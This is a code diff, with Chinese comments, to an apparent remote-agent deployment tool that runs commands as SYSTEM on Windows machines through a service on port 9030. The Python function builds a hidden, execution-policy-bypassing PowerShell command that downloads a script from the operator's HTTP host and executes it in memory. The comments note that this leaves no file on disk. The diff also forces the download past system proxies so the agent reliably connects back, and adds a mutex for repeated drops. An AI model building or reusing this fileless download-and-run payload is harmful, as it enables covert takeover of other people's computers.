@@ -38,6 +38,14 @@ $hostname = $env:COMPUTERNAME
 # IEX((New-Object Net.WebClient).DownloadString(...)) 是内存执行，$null。
 $selfPath = $MyInvocation.MyCommand.Path
 
+# 同机同端口只允许一个 Agent 脚本：重复投放时新脚本直接退出。
+# 否则两个脚本会互相顶掉对方的连接，日志里只剩「断开 / 连接成功」来回刷屏。
+$mutex = $null
+try {
+    $mutex = New-Object System.Threading.Mutex($false, ('Global\OsEasyAgent_' + $port))
+    if (-not $mutex.WaitOne(0, $false)) { exit 0 }
+} catch { }
+
 function B64S([string]$s) { [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($s)) }
 function B64D([string]$s) { [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s)) }
 function Send([string]$line) { $writer.WriteLine($line) }
@@ -322,9 +330,21 @@ def build_agent_cmd3(http_host, http_port, path="/agent.ps1"):
     """构造下发命令（cmd3 字段）：从本机 HTTP 拉脚本并就地执行。
 
     IEX(DownloadString) 是内存执行，目标机不留 .ps1 文件；所以「主动断开后的自清理」
-    在这种链路上没有文件可删，脚本里的 CleanSelf 会直接跳过。想要可清理的文件，
-    必须改成先存盘再 -File 执行——那会把痕迹写进磁盘，得不偿失。
+    在这种链路上没有文件可删，脚本里的 CleanSelf 会直接跳过。
+
+    两点现场加固（1.45.3）：
+
+      1. 用 Windows PowerShell 的绝对路径。kill3.bat 由 9030 服务以 SYSTEM 执行，它的
+         PATH 可能不含 WindowsPowerShell —— 与 1.12.4 修过的「Python 模式在 SYSTEM 下
+         找不到解释器」同一类问题；裸 `powershell` 在那种机器上永远起不来，表现为
+         「投放成功、永远等不到回连」。
+      2. 下载器显式清代理 + 按 UTF-8 解码：WebClient 默认走系统代理、按系统 ANSI 解码
+         响应，而脚本是 UTF-8（含中文）——不指定编码时中文会乱码，系统代理也会让请求
+         根本到不了本机（probe 脚本早就显式清过代理）。
     """
     url = "http://%s:%d%s" % (http_host, int(http_port), path)
-    return ("powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass "
-            "-Command \"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url)
+    ps = "%SystemRoot%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    code = ("$w=New-Object Net.WebClient;$w.Proxy=$null;"
+            "$w.Encoding=[Text.Encoding]::UTF8;IEX($w.DownloadString('%s'))" % url)
+    return ("%s -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass "
+            "-Command \"%s\"" % (ps, code))
